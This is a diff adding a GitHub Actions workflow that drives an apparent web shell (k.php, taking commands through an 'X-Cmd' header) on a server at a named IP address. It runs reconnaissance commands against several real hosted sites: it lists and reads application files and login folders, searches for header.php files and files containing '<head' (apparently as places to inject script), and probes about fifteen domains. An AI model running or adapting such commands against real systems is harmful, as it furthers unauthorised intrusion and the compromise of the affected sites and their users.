@@ -1,0 +1,16 @@
+name: i25278-recon3
+on:
+  workflow_dispatch:
+jobs:
+  r:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: recon3
+        run: |
+          run(){ curl -sk --max-time 35 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "echo ==HRMS==; find /home/maninorg/hrms.codelulu.com -maxdepth 4 -type f \( -name '*.php' -o -name '*.html' \) 2>/dev/null | grep -Ei '/app/Views|/public/' | head -60; echo ==HRMSG==; grep -RnilE '<head' /home/maninorg/hrms.codelulu.com/app/Views 2>/dev/null | head -30; echo ==HRMSINDEX==; cat /home/maninorg/hrms.codelulu.com/public/index.php 2>/dev/null | head -10"
+          run "echo ==NOVAPOD==; ls -la /home/maninorg/novapod.in/wp-content/themes; find /home/maninorg/novapod.in/wp-content/themes -maxdepth 2 -name header.php 2>/dev/null; echo ==RANJANA==; ls -la /home/maninorg/ranjana.novapod.in; find /home/maninorg/ranjana.novapod.in -maxdepth 3 -name 'header.php' -o -maxdepth 3 -name 'index.html' 2>/dev/null | head -20; echo ==KEKK==; ls -la /home/maninorg/kekkrokep.maninorg.us | head -20"
+          run "echo ==TEST3==; sed -n '1,80p' /home/maninorg/test3.maninorg.com/index.php; ls -la /home/maninorg/test3.maninorg.com/login /home/maninorg/test3.maninorg.com/Live /home/maninorg/test3.maninorg.com/live2 2>&1 | head -60; echo ==TEST3HEAD==; grep -RnilE '<head' /home/maninorg/test3.maninorg.com --include=*.php --include=*.html 2>/dev/null | head -30"
+          echo ==ORIGIN-STATUS==
+          for h in maninorg.com test.maninorg.com codelulu.com codelulu.maninorg.com test2.maninorg.com test3.maninorg.com hrms.codelulu.com novapod.in ranjana.novapod.in kekkrokep.maninorg.us uzletimegoldasok.maninorg.com shoplulu.codelulu.com api-shoplulu.codelulu.com seller-shoplulu.codelulu.com admin-shoplulu.codelulu.com; do printf '%-36s ' "$h"; curl -sk --max-time 20 -D /tmp/hh -o /tmp/bb --resolve "$h:443:167.235.12.115" "https://$h/" ; echo "code=$(head -1 /tmp/hh | tr -d '\r') len=$(wc -c </tmp/bb) title=$(grep -o -m1 '<title[^<]*' /tmp/bb | head -1)"; done
